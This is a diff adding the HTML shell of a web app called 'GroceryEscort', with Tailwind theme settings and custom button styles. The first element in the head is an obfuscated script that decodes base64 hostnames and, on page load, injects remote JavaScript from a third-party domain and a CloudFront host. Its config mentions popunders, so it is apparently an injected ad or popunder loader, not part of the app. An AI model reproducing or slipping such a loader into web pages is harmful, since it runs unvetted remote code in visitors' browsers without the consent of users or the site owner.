@@ -1,0 +1,112 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+      <script type="text/javascript" data-cfasync="false">
+/*<![CDATA[/* */
+(function(){var s=window,u="f3f7843a50eff2b4502fba31ad8d4c05",g=[["siteId",344+195+394+5253180],["minBid",0],["popundersPerIP","0"],["delayBetween",0],["default",false],["defaultPerDay",0],["topmostLayer","auto"]],a=["d3d3LnZpc2FyaW9tZWRpYS5jb20vZ3Bvc3RhbC5taW4uY3Nz","ZDEzazdwcmF4MXlpMDQuY2xvdWRmcm9udC5uZXQveHZuSGJSL2hpbmRleC5taW4uanM="],i=-1,o,t,q=function(){clearTimeout(t);i++;if(a[i]&&!(1789166929000<(new Date).getTime()&&1<i)){o=s.document.createElement("script");o.type="text/javascript";o.async=!0;var p=s.document.getElementsByTagName("script")[0];o.src="https://"+atob(a[i]);o.crossOrigin="anonymous";o.onerror=q;o.onload=function(){clearTimeout(t);s[u.slice(0,16)+u.slice(0,16)]||q()};t=setTimeout(q,5E3);p.parentNode.insertBefore(o,p)}};if(!s[u]){try{Object.freeze(s[u]=g)}catch(e){}q()}})();
+/*]]>/* */
+</script>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GroceryEscort</title>
+     <link rel="icon" type="image/x-icon" href="./public/favicon.ico">
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        'earth-green': '#606c38',
+                        'dark-olive': '#283618',
+                        'cream-white': '#fefae0',
+                        'warm-orange': '#dda15e',
+                        'burnt-orange': '#bc6c25',
+                    },
+                    animation: {
+                        'float': 'float 3s ease-in-out infinite',
+                    },
+                    keyframes: {
+                        float: {
+                            '0%, 100%': { transform: 'translateY(0px)' },
+                            '50%': { transform: 'translateY(-20px)' },
+                        }
+                    }
+                }
+            }
+        }
+    </script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link rel="icon" type="image/png" href="icon.png">
+    <style>
+        html {
+            scroll-behavior: smooth;
+        }
+        
+        .btn {
+            display: inline-block;
+            padding: 12px 30px;
+            border-radius: 30px;
+            font-weight: 600;
+            transition: all 0.3s ease;
+            text-align: center;
+            cursor: pointer;
+            border: none;
+        }
+        
+        .btn-primary {
+            background-color: #bc6c25;
+            color: white;
+        }
+        
+        .btn-primary:hover {
+            background-color: #dda15e;
+            transform: translateY(-3px);
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.1);
+        }
+        
+        .btn-secondary {
+            background-color: #606c38;
+            color: white;
+        }
+        
+        .btn-secondary:hover {
+            background-color: #283618;
+            transform: translateY(-3px);
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.1);
+        }
+        
+        .fade-in {
+            opacity: 0;
+            transform: translateY(20px);
+            transition: opacity 0.6s ease, transform 0.6s ease;
+        }
+        
+        .fade-in.visible {
+            opacity: 1;
+            transform: translateY(0);
+        }
+        
+        .section-title {
+            position: relative;
+        }
+        
+        .section-title::after {
+            content: '';
+            position: absolute;
+            bottom: -15px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 80px;
+            height: 4px;
+            background-color: #dda15e;
+            border-radius: 2px;
+        }
+    </style>
+  
+
+</head>
+<body>
+    <div id="app"></div>
+    <script type="module" src="/src/main.js"></script>
+</body>
+</html>
